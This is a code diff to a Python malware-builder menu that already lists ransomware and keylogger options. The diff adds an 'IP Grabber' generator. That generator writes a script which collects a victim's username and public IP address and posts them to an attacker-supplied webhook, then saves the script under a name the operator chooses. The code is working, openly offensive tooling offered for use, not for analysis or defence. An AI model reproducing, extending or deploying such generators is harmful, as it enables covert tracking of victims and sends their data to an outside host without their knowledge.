@@ -11,8 +11,9 @@ menu = r"""
 menu2 = """
 
 [0] Back to main
-[1] Ransomware (By ZaphkielSquad)
-[2] KeyLogger (By ZaphkielSquad)
+[1] Ransomware (By ＺaphkielSquad)
+[2] KeyLogger (By ＺaphkielSquad)
+[3] IP Grabber (By ＺaphkielSquad)
 """
 
 def show_menu():
@@ -174,6 +175,38 @@ with Listener(on_press=presionar_tecla, on_release=soltar_tecla) as listener:
     except Exception as e:
         gradient_print(f"[-] Error creating the file: {e}", start_color=(255,102,102), end_color=(139,0,0))
 
+def ip():
+    File2 = r"""
+import getpass
+import os
+import requests
+
+usuario = getpass.getuser()
+
+url = "https://api.ipify.org"
+
+ip = requests.get(url).text
+
+webhook = "{{webhook2}}"
+
+data = {
+    "content": f"usuario: {usuario} \n IP: {ip}"
+    }
+requests.post(webhook, json=data)"""
+    try:
+        gradient_print(f"File Name: ", start_color=(0,0,0), end_color=(255,255,255))
+        nombre_archivo = input().strip()
+        gradient_print(f"Enter Your Webhook: ", start_color=(0,0,0), end_color=(255,255,255))
+        webhook2 = input().strip()
+        code = File2
+        code = code.replace("{{webhook2}}", webhook2)
+        with open(f"{nombre_archivo}.py", "w", encoding="utf-8") as f:
+            f.write(code)
+
+        gradient_print(f"[+] Creado {nombre_archivo}.py", start_color=(144,238,144), end_color=(0,100,0))
+    except Exception as e:
+        gradient_print(f"[-] Error creating the file: {e}", start_color=(255,102,102), end_color=(139,0,0))
+
 def main():
     while True:
         os.system('cls' if os.name == 'nt' else 'clear')
@@ -189,7 +222,7 @@ def main():
             elif choice == 2:
                 key()
             elif choice == 3:
-                token()
+                ip()
             else:
                 log_with_time("\033[31m[!] Invalid choice \033[0m")
         except ValueError:
